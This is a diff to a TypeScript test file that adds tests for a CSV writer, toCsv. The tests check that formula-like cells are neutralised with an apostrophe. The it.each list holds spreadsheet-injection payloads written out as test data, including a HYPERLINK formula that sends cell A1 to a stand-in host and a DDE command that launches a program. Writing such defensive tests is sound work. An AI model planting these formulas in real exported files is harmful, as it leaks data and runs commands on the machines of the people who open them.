@@ -1,6 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { cpuTime } from "./cpu-time";
-import { decodeText, detectSeparator, parseCsv } from "./csv";
+import { decodeText, detectSeparator, parseCsv, toCsv } from "./csv";
 
 describe("decodeText", () => {
   it("reads UTF-8 and drops the BOM", () => {
@@ -158,4 +158,44 @@ describe("parseCsv", () => {
     expect(parseCsv(`"${'""'.repeat(10_000_000)}"`, ",")).toEqual([['"'.repeat(10_000_000)]]);
     // Wie oben: großes Feld, Zeitlimit für ausgelastete Runner.
   }, 30_000);
+});
+
+describe("toCsv", () => {
+  it("writes what parseCsv reads, with a BOM for Excel", () => {
+    const rows = [
+      ["Name", "Notiz"],
+      ["Weber; Jonas", 'sagt "Moin",\r\nund tschüss'],
+      ["Ümit", ""],
+    ];
+    const text = toCsv(rows, ";");
+    expect(text.startsWith("\uFEFF")).toBe(true);
+    expect(parseCsv(decodeText(new TextEncoder().encode(text)))).toEqual(rows);
+    expect(parseCsv(toCsv(rows, ",").slice(1))).toEqual(rows);
+  });
+
+  // Angriff: Ein Name, den eine andere Person gewählt hat, wird in der Tabelle zur Formel.
+  it.each([
+    '=HYPERLINK("https://boese.test?x="&A1,"klick")',
+    "+cmd|' /C calc'!A0",
+    "-2+3",
+    "@SUM(A1)",
+    " =1+1",
+    "\t=1+1",
+    "\r=1+1",
+    "\n=1+1",
+    "\u00a0=1+1",
+    "＝1+1",
+    "＋1",
+    "－1",
+    "＠SUM(A1)",
+  ])("keeps %j text", (attack) => {
+    const [[first, second]] = parseCsv(toCsv([["x", attack]], ";").slice(1)) as [string[]];
+    expect([first, second]).toEqual(["x", `'${attack}`]);
+  });
+
+  it("leaves what is no formula as it is", () => {
+    expect(toCsv([["a=b", "1-2", "anna@firma.de"]], ",")).toBe(
+      '\uFEFF"a=b","1-2","anna@firma.de"\r\n',
+    );
+  });
 });
